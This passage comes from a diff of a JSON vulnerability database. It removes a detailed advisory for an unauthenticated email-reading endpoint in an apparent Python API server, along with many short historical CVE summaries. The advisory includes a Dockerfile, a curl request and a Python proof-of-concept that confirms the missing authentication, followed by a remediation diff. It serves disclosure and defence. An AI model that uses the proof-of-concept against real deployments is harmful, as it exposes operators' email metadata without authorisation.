(`vuln-001/Dockerfile`) installs `fastapi`, `uvicorn`, and `pydantic`, copies the repository source, and starts `scripts/aetherbrowser/api_server.py` on port 8100.\n\n**Step 2 — Start the container:**\n\n```bash\ndocker run --rm -d --name vuln001-test -p 8100:8100 vuln001-aetherbrowser\n```\n\n**Step 3 — Run the PoC script:**\n\n```bash\npython3 vuln-001/poc.py --host 127.0.0.1 --port 8100\n```\n\nOr send the request manually with no authentication headers:\n\n```bash\ncurl -s -X POST http://127.0.0.1:8100/api/ops/check-email \\\n  -H 'Content-Type: application/json' \\\n  -d '{}'\n```\n\n**Expected result (no credentials configured):**\n\n```json\n{\n  \"output\": \"APOLLO EMAIL READER\\n============================================================\\n  [ProtonMail] No PROTONMAIL_BRIDGE_PASSWORD set\\n  [Gmail] No GMAIL_APP_PASSWORD set\\n\\nNo emails found.\\n\",\n  \"exit_code\": 0,\n  \"errors\": null\n}\n```\n\nHTTP status 200 is returned with no `401` or `403`, and the subprocess stdout appears in the response. In a production deployment with `PROTONMAIL_BRIDGE_PASSWORD` or `GMAIL_APP_PASSWORD` set, the response would contain real email metadata (senders, subjects, body snippets).\n\n**Dynamic test result (Phase 2):**\n\nThe Phase 2 dynamic test confirmed HTTP 200 with the `APOLLO EMAIL READER` banner in the response body. Server access log showed `\"POST /api/ops/check-email HTTP/1.1\" 200 OK` from an unauthenticated source. The subprocess was executed without any authentication gate being triggered.\n\n**Remediation:**\n\nAdd a mandatory API-key dependency to all `/api/ops/*` routes:\n\n```diff\n-from fastapi import FastAPI, HTTPException, Query, Request\n+from fastapi import Depends, FastAPI, Header, HTTPException, Query, Request, status\n\n+def require_ops_api_key(x_api_key: Optional[str] = Header(default=None)) -> None:\n+    expected = os.environ.get(\"AETHERBROWSER_OPS_API_KEY\", \"\").strip()\n+    if not expected:\n+        raise HTTPException(\n+            status_code=status.HTTP_503_SERVICE_UNAVAILABLE,\n+            detail=\"ops endpoints disabled: AETHERBROWSER_OPS_API_KEY is not configured\",\n+        )\n+    if not x_api_key or not hmac.compare_digest(x_api_key, expected):\n+        raise HTTPException(status_code=status.HTTP_401_UNAUTHORIZED, detail=\"invalid ops API key\")\n\n-@app.post(\"/api/ops/check-email\")\n+@app.post(\"/api/ops/check-email\", dependencies=[Depends(require_ops_api_key)])\n async def ops_check_email():\n```\n\nAdditionally, the server should default to `127.0.0.1` instead of `0.0.0.0`, and stdout from operational subprocesses should never be returned verbatim to callers.\n\n### Impact\n\nAn unauthenticated remote attacker who can reach port 8100 of a deployed SCBE-AETHERMOORE instance can:\n\n1. **Exfiltrate operator email metadata**: sender addresses, email subjects, and body snippets from the operator's ProtonMail or Gmail inbox are disclosed in the response.\n2. **Enumerate mail configuration**: even without active credentials, the API reveals which mail providers are configured and prints diagnostic output from internal tooling.\n3. **Trigger repeated IMAP sessions**: repeated calls to the endpoint cause repeated IMAP logins using the stored credentials, potentially generating account alerts or exhausting connection limits.\n\nThe vulnerability affects any deployment where `scripts/aetherbrowser/api_server.py` is running and reachable from an untrusted network. Because the server binds to `0.0.0.0` by default with wildcard CORS, cloud deployments and developer machines with exposed ports are directly affected. No credentials, tokens, or prior knowledge of the application are required by the attacker.\n\n### Reproduction artifacts\n\n#### `Dockerfile`\n\n```dockerfile\n# Dockerfile for VULN-001: Unauthenticated /api/ops/check-email endpoint\n# Reproduces CWE-306 (Missing Authentication for Critical Function) in\n# SCBE-AETHERMOORE api_server.py v4.2.1\n#\n# Build context: pypiAi_1296_issdandavis__SCBE-AETHERMOORE/ (parent of vuln-001/)\n# Build:  docker build -t vuln001-aetherbrowser -f vuln-001/Dockerfile .\n# Run:    docker run --rm -p 8100:8100 vuln001-aetherbrowser\n\nFROM python:3.11-slim\n\nWORKDIR /app\n\n# Install only the packages required for api_server.py to start.\n# All other imports (asyncio, subprocess, pathlib, etc.) are stdlib.\nRUN pip install --no-cache-dir \\\n    \"fastapi>=0.100.0\" \\\n    \"uvicorn[standard]>=0.27.0\" \\\n    \"pydantic>=2.0.0\"\n\n# Copy the repository source.\n# The build context is the report root (parent directory of vuln-001/).\nCOPY repo/ /app/\n\nEXPOSE 8100\n\n# Start the AetherBrowser API server on all interfaces at port 8100.\n# This replicates the production start command documented in api_server.py line 6-8.\nCMD [\"python\", \"scripts/aetherbrowser/api_server.py\"]\n```\n\n#### `poc.py`\n\n```python\n#!/usr/bin/env python3\n\"\"\"\nVULN-001 Proof-of-Concept: Unauthenticated /api/ops/check-email\n\nCWE-306 — Missing Authentication for Critical Function\nCVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N  (7.5 High)\n\nTarget: scripts/aetherbrowser/api_server.py (SCBE-AETHERMOORE v4.2.1)\n\nThis PoC demonstrates that:\n  1. POST /api/ops/check-email is accessible without any authentication token.\n  2. The server responds with HTTP 200 instead of 401/403.\n  3. The email-reading subprocess (email_reader.py) is executed and its stdout\n     is returned verbatim in the JSON response — confirming the unauthenticated\n     code path reaches the sensitive subprocess.\n\nUsage:\n    python3 poc.py [--host 127.0.0.1] [--port 8100]\n\"\"\"\n\nimport argparse\nimport json\nimport sys\nimport time\nimport urllib.error\nimport urllib.request\n\nTIMEOUT = 10\n\ndef wait_for_server(host: str, port: int, max_wait: int = 30) -> bool:\n    \"\"\"Poll the health endpoint until the server is ready.\"\"\"\n    url = f\"http://{host}:{port}/api/health\"\n    deadline = time.time() + max_wait\n    while time.time() < deadline:\n        try:\n            with urllib.request.urlopen(url, timeout=2) as resp:\n                if resp.status < 500:\n                    return True\n        except Exception:\n            pass\n        time.sleep(1)\n    return False\n\ndef send_unauthenticated_request(host: str, port: int) -> dict:\n    \"\"\"Send POST /api/ops/check-email with NO authentication headers.\"\"\"\n    url = f\"http://{host}:{port}/api/ops/check-email\"\n    req = urllib.request.Request(\n        url,\n        data=b\"{}\",\n        method=\"POST\",\n        headers={\"Content-Type\": \"application/json\"},\n        # NOTE: No Authorization header, no X-API-Key, no session cookie.\n    )\n    try:\n        with urllib.request.urlopen(req, timeout=TIMEOUT) as resp:\n            body = resp.read().decode(\"utf-8\", errors=\"replace\")\n            return {\"status\": resp.status, \"body\": body}\n    except urllib.error.HTTPError as exc:\n        body = exc.read().decode(\"utf-8\", errors=\"replace\")\n        return {\"status\": exc.code, \"body\": body}\n    except Exception as exc:\n        return {\"status\": -1, \"body\": str(exc)}\n\ndef main() -> int:\n    parser = argparse.ArgumentParser(description=\"VULN-001 PoC — unauthenticated check-email\")\n    parser.add_argument(\"--host\", default=\"127.0.0.1\")\n    parser.add_argument(\"--port\", type=int, default=8100)\n    args = parser.parse_args()\n\n    print(\"=\" * 60)\n    print(\"VULN-001 PoC: Unauthenticated /api/ops/check-email\")\n    print(\"=\" * 60)\n    print(f\"Target: http://{args.host}:{args.port}/api/ops/check-email\")\n    print()\n\n    # Wait for the server to be ready.\n    print(\"[*] Waiting for server to become ready ...\")\n    if not wait_for_server(args.host, args.port):\n        print(\"[!] Server did not become ready within 30 s — check the container\")\n        return 1\n    print(\"[+] Server is up\")\n    print()\n\n    # Send the unauthenticated exploit request.\n    print(\"[*] Sending unauthenticated POST /api/ops/check-email ...\")\n    result = send_unauthenticated_request(args.host, args.port)\n    status = result[\"status\"]\n    body = result[\"body\"]\n\n    print(f\"[*] HTTP status: {status}\")\n    print()\n    print(\"[*] Response body (first 1500 chars):\")\n    print(\"-\" * 60)\n    print(body[:1500])\n    print(\"-\" * 60)\n    print()\n\n    # Parse the JSON response if possible.\n    output_field = \"\"\n    try:\n        parsed = json.loads(body)\n        output_field = parsed.get(\"output\", \"\")\n    except Exception:\n        output_field = \"\"\n\n    # Determine pass/fail.\n    # PASS criteria:\n    #   (a) HTTP 200 — the request was NOT rejected with a 401/403.\n    #   (b) The response body contains the email-reader banner string\n    #       \"APOLLO EMAIL READER\", proving the subprocess was invoked.\n    # Note: Without real IMAP credentials the reader will print the banner\n    # and report \"No PROTONMAIL_BRIDGE_PASSWORD set\" / \"No GMAIL_APP_PASSWORD set\".\n    # With real credentials it would return live email metadata.\n\n    crit_auth = (status == 200)\n    crit_subprocess = (\"APOLLO EMAIL READER\" in output_field or \"APOLLO EMAIL READER\" in body)\n\n    print(\"[*] Criteria evaluation:\")\n    print(f\"    (a) HTTP 200 returned (no auth gate): {'PASS' if crit_auth else 'FAIL'} (got {status})\")\n    print(f\"    (b) Subprocess executed (banner in response): {'PASS' if crit_subprocess else 'FAIL'}\")\n    print()\n\n    if crit_auth and crit_subprocess:\n        print(\"[PASS] Vulnerability confirmed: POST /api/ops/check-email\")\n        print(\"       is reachable without authentication and the email-reading\")\n        print(\"       subprocess is executed, returning its output to the caller.\")\n        return 0\n    elif crit_auth and not crit_subprocess:\n        # Still a valid PASS for the auth-bypass aspect; subprocess may have\n        # errored out but the missing authentication is proven.\n        print(\"[PASS] Auth bypass confirmed: HTTP 200 without credentials.\")\n        print(\"       Subprocess output not captured (may have crashed), but\")\n        print(\"       the endpoint is unauthenticated — CWE-306 is confirmed.\")\n        return 0\n    else:\n        print(\"[FAIL] Could not confirm the vulnerability.\")\n        print(f\"       HTTP status was {status} — expected 200.\")\n        return 2\n\nif __name__ == \"__main__\":\n    sys.exit(main())\n```",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-09-25",
-      "modified": "2026-09-25",
-      "cwe": {
-        "cwe_id": "CWE-306",
-        "name": "Missing Authentication for Critical Function"
-      },
-      "references": [
-        "https://github.com/issdandavis/SCBE-AETHERMOORE/security/advisories/GHSA-q986-4x7x-gx39",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-57443",
-        "https://github.com/issdandavis/SCBE-AETHERMOORE/pull/2287",
-        "https://github.com/issdandavis/SCBE-AETHERMOORE/commit/ca833795e01eab060e92572e5f667c0c136b8c1e",
-        "https://github.com/issdandavis/SCBE-AETHERMOORE/commit/de7779b722c501dbcf4eae95dd51bb3984506fb1"
-      ],
-      "vulnerableProducts": [
-        "scbe-aethermoore pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-92130",
-      "summary": "Jenkins Pipeline: Multibranch Plugin 841.vec5b_9e1806ec and earlier does not set the appropriate context for credentials lookup in the resolveScm Pipeline step, allowing attackers with Item/Configure permission to access and capture credentials they are not entitled to.",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2026-09-16",
-      "modified": "2026-09-16",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-92130",
-        "https://www.jenkins.io/security/advisory/2026-09-16/#SECURITY-3729"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0075",
-      "summary": "Cross-site scripting vulnerability for Internet Information Server (IIS) 4.0, 5.0 and 5.1 allows remote attackers to execute arbitrary script as other web users via the error message used in a URL redirect (\"\"302 Object Moved\") message.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-04-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=101854677802990&w=2",
-        "http://www.cert.org/advisories/CA-2002-09.html",
-        "http://www.cisco.com/warp/public/707/Microsoft-IIS-vulnerabilities-MS02-018.shtml",
-        "http://www.iss.net/security_center/static/8804.php",
-        "http://www.kb.cert.org/vuls/id/520707"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0079",
-      "summary": "Buffer overflow in the chunked encoding transfer mechanism in Internet Information Server (IIS) 4.0 and 5.0 Active Server Pages allows attackers to cause a denial of service or execute arbitrary code.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-04-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=101846993304518&w=2",
-        "http://www.cert.org/advisories/CA-2002-09.html",
-        "http://www.cisco.com/warp/public/707/Microsoft-IIS-vulnerabilities-MS02-018.shtml",
-        "http://www.iss.net/security_center/static/8795.php",
-        "http://www.kb.cert.org/vuls/id/610291"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0147",
-      "summary": "Buffer overflow in the ASP data transfer mechanism in Internet Information Server (IIS) 4.0, 5.0, and 5.1 allows remote attackers to cause a denial of service or execute code, aka \"Microsoft-discovered variant of Chunked Encoding buffer overrun.\"",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-04-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cert.org/advisories/CA-2002-09.html",
-        "http://www.cisco.com/warp/public/707/Microsoft-IIS-vulnerabilities-MS02-018.shtml",
-        "http://www.iss.net/security_center/static/8796.php",
-        "http://www.kb.cert.org/vuls/id/669779",
-        "http://www.osvdb.org/3301"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0148",
-      "summary": "Cross-site scripting vulnerability in Internet Information Server (IIS) 4.0, 5.0 and 5.1 allows remote attackers to execute arbitrary script as other users via an HTTP error page.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-04-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cert.org/advisories/CA-2002-09.html",
-        "http://www.cisco.com/warp/public/707/Microsoft-IIS-vulnerabilities-MS02-018.shtml",
-        "http://www.iss.net/security_center/static/8803.php",
-        "http://www.kb.cert.org/vuls/id/886699",
-        "http://www.osvdb.org/3339"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0149",
-      "summary": "Buffer overflow in ASP Server-Side Include Function in IIS 4.0, 5.0 and 5.1 allows remote attackers to cause a denial of service and possibly execute arbitrary code via long file names.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-04-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cert.org/advisories/CA-2002-09.html",
-        "http://www.cisco.com/warp/public/707/Microsoft-IIS-vulnerabilities-MS02-018.shtml",
-        "http://www.iss.net/security_center/static/8798.php",
-        "http://www.kb.cert.org/vuls/id/721963",
-        "http://www.osvdb.org/3320"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1605",
-      "summary": "Buffer overflow in HP Tru64 UNIX 5.1a, 5.1, 5.0a, 4.0g, and 4.0f allows attackers to execute arbitrary code via a long _XKB_CHARSET environment variable to (1) dxpause, (2) dxconsole, or (3) dtsession.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-09-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://archives.neohapsis.com/archives/fulldisclosure/2002-q3/1203.html",
-        "http://wwss1pro.compaq.com/support/reference_library/viewdocument.asp?source=SRB0039W.xml&dt=11"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0191",
-      "summary": "Microsoft Internet Explorer 5.01, 5.5 and 6.0 allows remote attackers to view arbitrary files that contain the \"{\" character via script containing the cssText property of the stylesheet object, aka \"Local Information Disclosure through HTML Object\" vulnerability.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-05-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=101778302030981&w=2",
-        "http://www.iss.net/security_center/static/8740.php",
-        "http://www.securityfocus.com/bid/4411",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-023",
-        "http://marc.info/?l=bugtraq&m=101778302030981&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0192",
-      "summary": "Rejected reason: DO NOT USE THIS CANDIDATE NUMBER.  ConsultIDs: CVE-2002-0193, CVE-2002-1564.  Reason: This candidate was published with a description that identified a different vulnerability than what was identified in the original authoritative reference.  Notes: Consult CVE-2002-0193 or CVE-2002-1564 to find the identifier for the proper issue",
-      "cvssScore": null,
-      "severity": "Unknown",
-      "published": "2002-05-29",
-      "modified": null,
-      "cwe": null,
-      "references": [],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0193",
-      "summary": "Microsoft Internet Explorer 5.01 and 6.0 allow remote attackers to execute arbitrary code via malformed Content-Disposition and Content-Type header fields that cause the application for the spoofed file type to pass the file back to the operating system for handling rather than raise an error message, aka the first variant of the \"Content Disposition\" vulnerability.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-05-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/4752",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-023",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/9085",
-        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A27",
-        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A99"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0232",
-      "summary": "Directory traversal vulnerability in Multi Router Traffic Grapher (MRTG) allows remote attackers to read portions of arbitrary files via a .. (dot dot) in the cfg parameter for (1) 14all.cgi, (2) 14all-1.1.cgi, (3) traffic.cgi, or (4) mrtg.cgi.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-05-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=101266821909189&w=2",
-        "http://www.iss.net/security_center/static/8062.php",
-        "http://www.securityfocus.com/bid/4017",
-        "http://marc.info/?l=bugtraq&m=101266821909189&w=2",
-        "http://www.iss.net/security_center/static/8062.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0233",
-      "summary": "Directory traversal vulnerability in eshare Expressions 4 Web server allows remote attackers to read arbitrary files via a .. (dot dot) in an HTTP request.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-05-29",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=101292885809975&w=2",
-        "http://www.iss.net/security_center/static/8079.php",
-        "http://www.securityfocus.com/bid/4029",
-        "http://marc.info/?l=bugtraq&m=101292885809975&w=2",
-        "http://www.iss.net/security_center/static/8079.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1061",
-      "summary": "HP Laserjet printers with JetDirect cards, when configured with TCP/IP, can be configured without a password, which allows remote attackers to connect to the printer and change its IP address or disable logging.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1997-10-04",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=87602248518480&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1876",
-        "http://marc.info/?l=bugtraq&m=87602248518480&w=2",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1876"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0589",
-      "summary": "Cisco IOS 11.1(x) through 11.3(x) and 12.0(x) through 12.2(x), when configured for BGP routing, allows remote attackers to cause a denial of service (device reload) via malformed BGP (1) OPEN or (2) UPDATE messages.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.cisco.com/warp/public/707/cisco-sa-20040616-bgp.shtml",
-        "http://www.kb.cert.org/vuls/id/784540",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16427",
-        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A4948",
-        "http://www.cisco.com/warp/public/707/cisco-sa-20040616-bgp.shtml"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0591",
-      "summary": "Cross-site scripting (XSS) vulnerability in the print_header_uc function for SqWebMail 4.0.4 and earlier, and possibly 3.x, allows remote attackers to inject arbitrary web script or HRML via (1) e-mail headers or (2) a message with a \"message/delivery-status\" MIME Content-Type.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=108786212220140&w=2",
-        "http://secunia.com/advisories/11918/",
-        "http://www.debian.org/security/2004/dsa-533",
-        "http://www.gentoo.org/security/en/glsa/glsa-200408-02.xml",
-        "http://www.securityfocus.com/bid/10588"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0596",
-      "summary": "The Equalizer Load-balancer for serial network interfaces (eql.c) in Linux kernel 2.6.x up to 2.6.7 allows local users to cause a denial of service via a non-existent device name that triggers a null dereference.",
-      "cvssScore": 2.1,
-      "severity": "Low",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://linux.bkbits.net:8080/linux-2.6/cset%4040d4aa72hPLWy-jMLr0eJAXMxHcNZg",
-        "http://www.securityfocus.com/bid/10730",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16694",
-        "http://linux.bkbits.net:8080/linux-2.6/cset%4040d4aa72hPLWy-jMLr0eJAXMxHcNZg",
-        "http://www.securityfocus.com/bid/10730"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0639",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in Squirrelmail 1.2.10 and earlier allow remote attackers to inject arbitrary HTML or script via (1) the $mailer variable in read_body.php, (2) the $senderNames_part variable in mailbox_display.php, and possibly other vectors including (3) the $event_title variable or (4) the $event_text variable.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://bugs.debian.org/cgi-bin/bugreport.cgi?bug=257973",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000858",
-        "http://marc.info/?l=bugtraq&m=108611554415078&w=2",
-        "http://www.debian.org/security/2004/dsa-535",
-        "http://www.rs-labs.com/adv/RS-Labs-Advisory-2004-1.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0640",
-      "summary": "Format string vulnerability in the SSL_set_verify function in telnetd.c for SSLtelnet daemon (SSLtelnetd) 0.13 allows remote attackers to execute arbitrary code.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-08-06",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.debian.org/security/2004/dsa-529",
-        "http://www.idefense.com/application/poi/display?id=114&type=vulnerabilities",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/16653",
-        "http://www.debian.org/security/2004/dsa-529",
-        "http://www.idefense.com/application/poi/display?id=114&type=vulnerabilities"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1730",
-      "summary": "Cross-site scripting (XSS) vulnerability in Mantis bugtracker allows remote attackers to inject arbitrary web script or HTML via (1) the return parameter to login_page.php, (2) e-mail field in signup.php, (3) action parameter to login_select_proj_page.php, or (4) hide_status parameter to view_all_set.php.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=109312225727345&w=2",
-        "http://secunia.com/advisories/12338",
-        "http://www.securityfocus.com/bid/10994",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17066",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17069"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1734",
-      "summary": "PHP remote file inclusion vulnerability in Mantis 0.19.0a allows remote attackers to execute arbitrary PHP code by modifying the (1) t_core_path parameter to bug_api.php or (2) t_core_dir parameter to relationship_api.php to reference a URL on a remote web server that contains the code.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=109313416727851&w=2",
-        "http://www.securityfocus.com/bid/10993",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/17065",
-        "http://marc.info/?l=bugtraq&m=109313416727851&w=2",
-        "http://www.securityfocus.com/bid/10993"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0105",
-      "summary": "Multiple buffer overflows in Metamail 2.7 and earlier allow remote attackers to execute arbitrary code.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2004-q1/0041.html",
-        "http://marc.info/?l=bugtraq&m=107713476911429&w=2",
-        "http://secunia.com/advisories/10908",
-        "http://www.ciac.org/ciac/bulletins/o-083.shtml",
-        "http://www.debian.org/security/2004/dsa-449"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1879",
-      "summary": "Cross-site scripting (XSS) vulnerability in PHPKIT 1.6.03 allows allows remote attackers to inject arbitrary web script or HTML via forum messages.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=108067894822358&w=2",
-        "http://www.securityfocus.com/bid/10013",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/15681",
-        "http://marc.info/?l=bugtraq&m=108067894822358&w=2",
-        "http://www.securityfocus.com/bid/10013"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1752",
-      "summary": "csChatRBox.cgi in CGIScript.net csChat-R-Box allows remote attackers to execute arbitrary Perl code via the setup parameter, which is processed by the Perl eval function.",
-      "cvssScore": 7.5,
-      "severity": "High",
       "published": "2002-12-31",
       "modified": null,
       "cwe": "CWE-94",
       "references": [
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/04/msg00106.html",
-        "http://www.securityfocus.com/bid/4452",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/8636",
-        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/04/msg00106.html",
-        "http://www.securityfocus.com/bid/4452"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0000.html",
+        "http://securitytracker.com/id?1005733",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/10758",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0000.html",
+        "http://securitytracker.com/id?1005733"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2001-0394",
-      "summary": "Remote manager service in Website Pro 3.0.37 allows remote attackers to cause a denial of service via a series of malformed HTTP requests to the /dyn directory.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-08-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-03/0425.html",
-        "http://www.osvdb.org/5669",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6295",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-03/0425.html",
-        "http://www.osvdb.org/5669"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0556",
-      "summary": "The Nirvana Editor (NEdit) 5.1.1 and earlier allows a local attacker to overwrite other users' files via a symlink attack on (1) backup files or (2) temporary files used when nedit prints a file or portions of a file.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2001-08-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.debian.org/security/2001/dsa-053",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-042.php3",
-        "http://www.nedit.org/archives/develop/2001-Feb/0391.html",
-        "http://www.novell.com/linux/security/advisories/2001_014_nedit.html",
-        "http://www.redhat.com/support/errata/RHSA-2001-061.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0560",
-      "summary": "Buffer overflow in Vixie cron 3.0.1-56 and earlier could allow a local attacker to gain additional privileges via a long username (> 20 characters).",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2001-08-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0197.html",
-        "http://archives.neohapsis.com/archives/linux/immunix/2001-q1/0066.html",
-        "http://www-1.ibm.com/support/search.wss?rs=0&q=IY17048&apar=only",
-        "http://www-1.ibm.com/support/search.wss?rs=0&q=IY17261&apar=only",
-        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-022.php3"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0624",
-      "summary": "The rstat/rstatd service is running.",
-      "cvssScore": 0,
-      "severity": "Low",
-      "published": "1999-01-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://www.cve.org/CVERecord?id=CVE-1999-0624",
-        "https://www.cve.org/CVERecord?id=CVE-1999-0624"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0625",
-      "summary": "The rpc.rquotad service is running.",
-      "cvssScore": 0,
-      "severity": "Low",
-      "published": "1999-01-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
